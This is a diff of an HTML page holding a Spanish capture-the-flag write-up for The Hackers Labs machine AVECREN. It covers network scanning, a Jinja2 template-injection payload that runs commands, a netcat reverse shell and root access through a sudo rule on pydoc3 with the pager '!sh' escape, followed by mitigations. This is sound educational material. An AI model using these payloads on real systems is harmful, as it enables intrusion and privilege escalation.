@@ -1,4 +1,220 @@
-<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>AVECREN (CaldoPollo) | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · LINUX · PAN COMIDO</p><h1>AVECREN (CaldoPollo) — SSTI y sudo</h1><p>Laboratorio autorizado de seguridad ofensiva. Este informe documenta la superficie expuesta, los hallazgos y el impacto confirmado.</p><h2>1. Reconocimiento</h2><p>SSH 22, Apache 2.4.57 en 80 y Werkzeug 2.2.2 con Python 3.11.2 en 8089.</p><p>La enumeración permite priorizar servicios según la información que exponen y comprobar hipótesis antes de atribuirles vulnerabilidades.</p><h2>2. Acceso inicial</h2><p>Una prueba aritmética en el parámetro user confirmó evaluación de expresiones Jinja2 en el servidor.</p><p>SSTI ocurre cuando datos no confiables pasan a formar parte de una plantilla ejecutable. Una respuesta aritmética distingue la evaluación de la simple reflexión de texto.</p><h2>3. Enumeración interna</h2><p>Se verificó ejecución como caldo (UID 1000) y se preparó una pseudoterminal.</p><p>La identidad caldo demuestra que la aplicación no se ejecutaba inicialmente como root. La pseudoterminal facilita la interacción con programas que requieren terminal.</p><h2>4. Privilegios e impacto</h2><p>Una regla NOPASSWD sobre pydoc3 y las capacidades del paginador permitieron alcanzar privilegios administrativos según el autor. No se conserva el id final.</p><p>La documentación y los paginadores pueden invocar funciones externas. Su ejecución privilegiada debe evaluarse como una capacidad más amplia que la lectura.</p><h2>5. Validación técnica</h2><p>Comandos de referencia para comprobar identidad, grupos y permisos locales en un laboratorio Linux. No representan una transcripción de la sesión original.</p><pre><code>id
-whoami
-groups
-sudo -l</code></pre><h2>6. Mitigaciones</h2><p>Usar plantillas fijas, tratar entradas como datos y restringir herramientas interactivas en sudo.</p><p>Desde una perspectiva defensiva, conviene verificar las correcciones mediante una nueva revisión de permisos, configuración y registros de autenticación y ejecución.</p><h2>Conclusión</h2><p>SSTI y sudo: el análisis relaciona la exposición inicial con los permisos efectivos y el alcance del compromiso. Se omiten contraseñas y valores de flags; las limitaciones de evidencia se indican en cada fase.</p><p><strong>Autor:</strong> FrankyHE · Laboratorio autorizado.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
+<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="Writeup ampliado de AVECREN en The Hackers Labs: reconocimiento, explotación, escalada, análisis y mitigaciones."><title>AVECREN | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · WRITEUP AMPLIADO · PAN COMIDO</p><h1>AVECREN — Resolución explicada</h1><p>Documentación ampliada a partir del informe de laboratorio original. Los comandos, las observaciones y las explicaciones se presentan con fines formativos en un entorno autorizado. Las credenciales y los valores de las flags se han omitido deliberadamente.</p><h2><strong>Informe de repaso — AVECREN</strong></h2>
+<p>TheHackersLabs · Caldo de Avecren · Laboratorio Linux</p>
+<p>Máquina objetivo</p>
+<p><strong>192.168.0.36</strong></p>
+<p>Máquina atacante</p>
+<p><strong>192.168.0.34</strong></p>
+<p>Usuario comprometido</p>
+<p><strong>caldo</strong></p>
+<p>Privilegio final</p>
+<p><strong>root</strong></p>
+<p><strong>Estado: completada</strong></p>
+<p>Root conseguido</p>
+<h3><strong>1. Resumen de la explotación</strong></h3>
+<ul>
+<li><strong>Reconocimiento de red</strong></li>
+</ul>
+<p>    Identificamos la IP de la máquina objetivo mediante <code>arp-scan</code>.</p>
+<ul>
+<li><strong>Enumeración de servicios</strong></li>
+</ul>
+<p>    Descubrimos SSH en el puerto 22, Apache en el 80 y una aplicación Python en el 8089.</p>
+<ul>
+<li><strong>Descubrimiento de SSTI</strong></li>
+</ul>
+<p>    El parámetro <code>user</code> de la aplicación web evaluaba expresiones Jinja2.</p>
+<ul>
+<li><strong>Ejecución remota de comandos</strong></li>
+</ul>
+<p>    Aprovechamos la SSTI para ejecutar comandos del sistema como el usuario <code>caldo</code>.</p>
+<ul>
+<li><strong>Obtención de reverse shell</strong></li>
+</ul>
+<p>    Conseguimos una conexión desde la víctima hacia nuestro Parrot.</p>
+<ul>
+<li><strong>Enumeración de privilegios</strong></li>
+</ul>
+<p>    <code>sudo -l</code> reveló que podíamos ejecutar <code>/usr/bin/pydoc3</code> como root sin contraseña.</p>
+<ul>
+<li><strong>Escalada a root</strong></li>
+</ul>
+<p>    Utilizamos el paginador asociado a <code>pydoc3</code> para abrir una shell privilegiada.</p>
+<h3><strong>2. Reconocimiento inicial</strong></h3>
+<p>Primero buscamos los dispositivos activos en nuestra red local.</p>
+<pre><code>arp-scan -I ens33 --localnet --ignoredups</code></pre>
+<p>El resultado permitió identificar:</p>
+<table><tr><th>Equipo</th><th>IP</th></tr><tr><td>Parrot (atacante)</td><td><code>192.168.0.34</code></td></tr><tr><td>AVECREN (víctima)</td><td><code>192.168.0.36</code></td></tr></table>
+<p><strong>Concepto importante:</strong> <code>arp-scan</code> utiliza solicitudes ARP para descubrir dispositivos en la misma red de capa 2. Es especialmente útil en laboratorios con máquinas virtuales.</p>
+<p>A continuación realizamos un escaneo de todos los puertos TCP:</p>
+<pre><code>nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.0.36 -oG allPorts</code></pre>
+<h3><strong>Significado de los parámetros</strong></h3>
+<table><tr><th>Parámetro</th><th>Función</th></tr><tr><td><code>-p-</code></td><td>Escanea los 65.535 puertos TCP</td></tr><tr><td><code>--open</code></td><td>Muestra los puertos abiertos</td></tr><tr><td><code>-sS</code></td><td>Escaneo TCP SYN</td></tr><tr><td><code>--min-rate 5000</code></td><td>Solicita una velocidad mínima de paquetes</td></tr><tr><td><code>-vvv</code></td><td>Aumenta la información mostrada</td></tr><tr><td><code>-n</code></td><td>Evita resolución DNS</td></tr><tr><td><code>-Pn</code></td><td>Omite la comprobación inicial de disponibilidad</td></tr><tr><td><code>-oG</code></td><td>Guarda el resultado en formato grepable</td></tr></table>
+<p>Después enumeramos los servicios detectados:</p>
+<pre><code>nmap -sCV -p22,80,8089 192.168.0.36 -oN targeted</code></pre>
+<h3><strong>Resultados</strong></h3>
+<table><tr><th>Puerto</th><th>Servicio</th><th>Versión</th></tr><tr><td>22</td><td>SSH</td><td>OpenSSH 9.2p1</td></tr><tr><td>80</td><td>HTTP</td><td>Apache 2.4.57</td></tr><tr><td>8089</td><td>HTTP</td><td>Werkzeug 2.2.2 / Python 3.11.2</td></tr></table>
+<p><strong>Aprendizaje:</strong> no debemos centrarnos únicamente en los puertos habituales. El puerto <code>8089</code> resultó ser el punto de entrada de la máquina.</p>
+<h3><strong>3. Enumeración web</strong></h3>
+<h3><strong>Puerto 80: Apache</strong></h3>
+<p>Encontramos la página predeterminada de Apache.</p>
+<p>Realizamos enumeración de directorios con Gobuster, utilizando diccionarios como <code>common.txt</code> y <code>medium.txt</code>.</p>
+<p>Entre los resultados aparecieron:</p>
+<pre><code>/javascript       301
+/server-status    403
+/index.html       200</code></pre>
+<p>No encontramos un vector útil en este servicio.</p>
+<h3><strong>Puerto 8089: aplicación Flask</strong></h3>
+<p>Al consultar la aplicación:</p>
+<pre><code>curl -i http://192.168.0.36:8089/</code></pre>
+<p>Observamos un formulario HTML con un parámetro llamado <code>user</code>.</p>
+<p>Cuando enviamos:</p>
+<pre><code>http://192.168.0.36:8089/?user=Fran</code></pre>
+<p>La página respondía:</p>
+<pre><code>&lt;h1&gt;Hola Fran&lt;/h1&gt;</code></pre>
+<p>Esto demostraba que la aplicación utilizaba el valor recibido del usuario para construir una respuesta HTML.</p>
+<p><strong>Importante:</strong> reflejar un parámetro no demuestra por sí solo que exista una vulnerabilidad. Necesitábamos comprobar cómo se procesaba ese valor.</p>
+<h3><strong>4. Descubrimiento de SSTI</strong></h3>
+<p>SSTI significa _Server-Side Template Injection_, o inyección de plantillas del lado del servidor.</p>
+<p>Sucede cuando una aplicación interpreta contenido controlado por un usuario como parte de una plantilla ejecutable.</p>
+<h3><strong>Prueba inicial</strong></h3>
+<p>Enviamos:</p>
+<pre><code>curl -sG &quot;http://192.168.0.36:8089/&quot; \
+  --data-urlencode 'user={{7*7}}'</code></pre>
+<p>La aplicación devolvió:</p>
+<pre><code>&lt;h1&gt;Hola 49&lt;/h1&gt;</code></pre>
+<p>¿Por qué es importante esta respuesta?</p>
+<h3>*<em>{{7</em>7}}**</h3>
+<p>Entrada</p>
+<h3><strong>49</strong></h3>
+<p>Salida</p>
+<p>El servidor evaluó una operación matemática en lugar de mostrarla como texto. Esta fue la primera evidencia de SSTI.</p>
+<h3><strong>Identificación del motor de plantillas</strong></h3>
+<p>Después ejecutamos:</p>
+<pre><code>curl -sG &quot;http://192.168.0.36:8089/&quot; \
+  --data-urlencode 'user={{config}}'</code></pre>
+<p>La aplicación devolvió información de configuración de Flask.</p>
+<p>Esto reforzó la identificación de <strong>Flask con Jinja2</strong>.</p>
+<h3><strong>¿Qué es Jinja2?</strong></h3>
+<p>Jinja2 es un motor de plantillas de Python. Permite generar HTML dinámico mediante variables, expresiones y estructuras de control.</p>
+<p>Por ejemplo:</p>
+<pre><code>&lt;h1&gt;Hola {{ usuario }}&lt;/h1&gt;</code></pre>
+<p>La vulnerabilidad aparece cuando se interpreta una plantilla construida con entrada no confiable, en lugar de tratar esa entrada únicamente como datos.</p>
+<h3><strong>5. De SSTI a ejecución remota de comandos</strong></h3>
+<p>Una vez identificada la vulnerabilidad, comprobamos si podíamos ejecutar comandos del sistema operativo.</p>
+<p>Utilizamos:</p>
+<pre><code>curl -sG &quot;http://192.168.0.36:8089/&quot; \
+  --data-urlencode &quot;user={{cycler.__init__.__globals__.os.popen('id').read()}}&quot;</code></pre>
+<h3><strong>Resultado</strong></h3>
+<pre><code>uid=1000(caldo) gid=1000(caldo) grupos=1000(caldo)</code></pre>
+<p>¡Habíamos conseguido ejecución remota de comandos!</p>
+<h3><strong>Desglose del payload</strong></h3>
+<table><tr><th>Elemento</th><th>Función</th></tr><tr><td><code>{{ ... }}</code></td><td>Delimita una expresión Jinja2</td></tr><tr><td><code>cycler</code></td><td>Objeto accesible desde el entorno de plantillas</td></tr><tr><td><code>__init__</code></td><td>Referencia al inicializador de la clase</td></tr><tr><td><code>__globals__</code></td><td>Permite acceder a variables globales de esa función</td></tr><tr><td><code>os</code></td><td>Módulo de Python para interactuar con el sistema</td></tr><tr><td><code>popen('id')</code></td><td>Ejecuta el comando <code>id</code></td></tr><tr><td><code>read()</code></td><td>Recupera la salida del comando</td></tr></table>
+<p><strong>Concepto clave:</strong> una SSTI no siempre permite ejecutar comandos. En esta máquina, el acceso a objetos internos de Python permitió convertirla en RCE (_Remote Code Execution_).</p>
+<h3><strong>Enumeración del usuario</strong></h3>
+<p>Ejecutamos también:</p>
+<pre><code>curl -sG &quot;http://192.168.0.36:8089/&quot; \
+  --data-urlencode &quot;user={{cycler.__init__.__globals__.os.popen('pwd; ls -la').read()}}&quot;</code></pre>
+<p>Encontramos que el proceso trabajaba en <code>/home/caldo</code> y que existía un archivo:</p>
+<pre><code>/home/caldo/user.txt</code></pre>
+<p>Ese archivo era legible por el usuario <code>caldo</code>, por lo que disponíamos de acceso para recuperar la flag de usuario.</p>
+<h3><strong>6. Obtención de reverse shell</strong></h3>
+<p>Hasta ese momento dependíamos de enviar una petición HTTP cada vez que queríamos ejecutar un comando.</p>
+<p>Para trabajar con mayor comodidad, pasamos a una reverse shell.</p>
+<h3><strong>¿Qué es una reverse shell?</strong></h3>
+<p>Es una conexión en la que la máquina víctima inicia una comunicación hacia el equipo atacante y le proporciona acceso a una consola.</p>
+<h3><strong>Listener en Parrot</strong></h3>
+<p>Preparamos Netcat:</p>
+<pre><code>nc -lvnp 4444</code></pre>
+<p>Parámetros:</p>
+<ul>
+<li><code>-l</code>: escuchar conexiones.</li>
+</ul>
+<ul>
+<li><code>-v</code>: mostrar información adicional.</li>
+</ul>
+<ul>
+<li><code>-n</code>: no resolver nombres.</li>
+</ul>
+<ul>
+<li><code>-p 4444</code>: utilizar el puerto 4444.</li>
+</ul>
+<p>Después aprovechamos la SSTI para lanzar una conexión inversa hacia <code>192.168.0.34:4444</code>.</p>
+<p>Tras las pruebas, conseguimos una consola interactiva como:</p>
+<pre><code>caldo@CaldoPollo:/$</code></pre>
+<p>Comprobamos nuestros privilegios:</p>
+<pre><code>id</code></pre>
+<p>Resultado:</p>
+<pre><code>uid=1000(caldo) gid=1000(caldo) grupos=1000(caldo)</code></pre>
+<p><strong>Aprendizaje:</strong> la reverse shell no nos convirtió en root. Simplemente nos proporcionó una forma más cómoda de utilizar los privilegios del usuario comprometido.</p>
+<h3><strong>7. Enumeración de privilegios con sudo</strong></h3>
+<p>Una vez dentro, ejecutamos:</p>
+<pre><code>sudo -l</code></pre>
+<p>Resultado relevante:</p>
+<pre><code>User caldo may run the following commands on CaldoPollo:
+    (root) NOPASSWD: /usr/bin/pydoc3</code></pre>
+<p>Este fue el hallazgo fundamental de la escalada.</p>
+<h3><strong>¿Qué significa?</strong></h3>
+<ul>
+<li><code>(root)</code>: el programa puede ejecutarse con los privilegios del usuario root.</li>
+</ul>
+<ul>
+<li><code>NOPASSWD</code>: no se necesita contraseña.</li>
+</ul>
+<ul>
+<li><code>/usr/bin/pydoc3</code>: es el ejecutable autorizado.</li>
+</ul>
+<h3><strong>¿Por qué es peligroso?</strong></h3>
+<p><code>pydoc3</code> es una herramienta legítima para consultar documentación de Python.</p>
+<p>Sin embargo, puede utilizar programas externos para mostrar esa documentación. Si uno de esos programas permite ejecutar comandos, podemos aprovecharlo para salir del entorno previsto.</p>
+<p>Este tipo de técnica se conoce como <strong>escape a shell mediante un binario autorizado</strong>.</p>
+<h3><strong>8. Escalada de privilegios con pydoc3</strong></h3>
+<p>Primero probamos:</p>
+<pre><code>sudo /usr/bin/pydoc3 os</code></pre>
+<p>El comando mostraba una enorme cantidad de documentación y regresaba directamente al prompt.</p>
+<h3><strong>¿Por qué no funcionó inicialmente?</strong></h3>
+<p>Nuestra reverse shell no estaba suficientemente preparada para utilizar el paginador de forma interactiva.</p>
+<p>Aunque teníamos ejecución de comandos, necesitábamos comprobar el entorno de terminal.</p>
+<h3><strong>Creación de una pseudoterminal</strong></h3>
+<p>Ejecutamos:</p>
+<pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'</code></pre>
+<p>Y verificamos:</p>
+<pre><code>tty</code></pre>
+<p>Resultado:</p>
+<pre><code>/dev/pts/0</code></pre>
+<p>Esto confirmó que la shell disponía de una pseudoterminal.</p>
+<h3><strong>¿Qué es una PTY?</strong></h3>
+<p>Una _pseudoterminal_ proporciona a los programas una interfaz similar a una terminal real.</p>
+<p>Es importante porque algunas aplicaciones necesitan capacidades interactivas para funcionar correctamente.</p>
+<h3><strong>Explotación del paginador</strong></h3>
+<p>Volvimos a ejecutar:</p>
+<pre><code>sudo /usr/bin/pydoc3 os</code></pre>
+<p>Dentro del paginador utilizamos:</p>
+<pre><code>!sh</code></pre>
+<p>En <code>less</code>, la secuencia <code>!</code> permite invocar un comando del sistema.</p>
+<p>Como el paginador se había iniciado desde un proceso ejecutado con privilegios de root, la shell resultante heredó esos privilegios.</p>
+<p>Finalmente, conseguimos root, según la confirmación del laboratorio.</p>
+<h3><strong>9. Cadena de ataque completa</strong></h3>
+<p><strong>Reconocimiento</strong></p>
+<p>arp-scan + Nmap</p>
+<p><strong>Aplicación Flask vulnerable</strong></p>
+<p>Puerto 8089 · parámetro user</p>
+<p><strong>SSTI en Jinja2</strong></p>
+<p>{{7*7}} → 49</p>
+<p><strong>RCE y reverse shell</strong></p>
+<p>Acceso como caldo · UID 1000</p>
+<p><strong>sudo -l</strong></p>
+<p>pydoc3 con NOPASSWD</p>
+<p><strong>Acceso root</strong></p>
+<p>Escape del paginador con !sh</p>
+<h3><strong>10. Conceptos que debes memorizar</strong></h3>
+<table><tr><th>Concepto</th><th>Qué debes recordar</th></tr><tr><td>SSTI</td><td>Entrada interpretada como una plantilla ejecutable</td></tr><tr><td>Jinja2</td><td>Motor de plantillas de Python utilizado por Flask</td></tr><tr><td>RCE</td><td>Capacidad de ejecutar comandos en el sistema remoto</td></tr><tr><td>Reverse shell</td><td>La víctima se conecta al equipo atacante</td></tr><tr><td><code>sudo -l</code></td><td>Enumera los comandos que podemos ejecutar mediante sudo</td></tr><tr><td><code>NOPASSWD</code></td><td>Permite ejecutar un comando autorizado sin contraseña</td></tr><tr><td>PTY</td><td>Proporciona funciones de terminal interactiva</td></tr><tr><td><code>pydoc3</code></td><td>Herramienta de documentación de Python</td></tr><tr><td><code>less</code></td><td>Paginador que puede ejecutar comandos mediante <code>!</code></td></tr><tr><td>GTFOBins</td><td>Referencia de técnicas para aprovechar funcionalidades de binarios Unix</td></tr></table>
+<h3><strong>12. Conclusiones y medidas de seguridad</strong></h3>
+<p>Esta máquina nos ha enseñado dos fallos de seguridad diferentes que, combinados, permitieron comprometer completamente el sistema.</p>
+<p><strong>Primera vulnerabilidad: SSTI en Flask/Jinja2.</strong> La aplicación interpretaba contenido del usuario como código de plantilla, lo que permitió ejecutar comandos con los privilegios de <code>caldo</code>. La solución consiste en no construir plantillas ejecutables con entradas no confiables y utilizar las variables de plantilla correctamente.</p>
+<p><strong>Segunda vulnerabilidad: configuración insegura de sudo.</strong> El usuario podía ejecutar <code>pydoc3</code> como root sin contraseña. La solución es retirar ese permiso o sustituirlo por una operación específica y restringida que no permita lanzar comandos arbitrarios.</p>
+<h3><strong>Valoración del laboratorio</strong></h3>
+<p>Dificultad estimada: fácil</p>
+<p>Técnicas: web + Linux</p>
+<p>Aunque la cadena de explotación es relativamente corta, AVECREN es especialmente útil para aprender a identificar una SSTI, convertirla en RCE y reconocer una mala configuración de <code>sudo</code>.</p>
+<p><strong>La lección más importante:</strong> conseguir una shell no significa haber terminado el pentesting. La enumeración local posterior puede revelar el camino hacia root, como ocurrió con <code>sudo -l</code> y <code>pydoc3</code>.</p>
+<p>Nota de trazabilidad: la obtención final de root se basa en tu confirmación. No hemos recogido en el chat la salida exacta de <code>id</code> como root ni el contenido de las flags.</p><h2>Aprendizajes y defensa</h2><p>El reconocimiento sirve para formular hipótesis, no para asumir vulnerabilidades por el mero hecho de encontrar un servicio. Cada salto de privilegios debe validarse con evidencias y contextualizarse. Las mitigaciones deben corregir la causa raíz: exposición de información, uso inseguro de intérpretes, permisos excesivos o ejecución privilegiada de contenido modificable.</p><p><strong>Estado:</strong> máquina resuelta en laboratorio autorizado. Informe ampliado sobre las notas originales.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
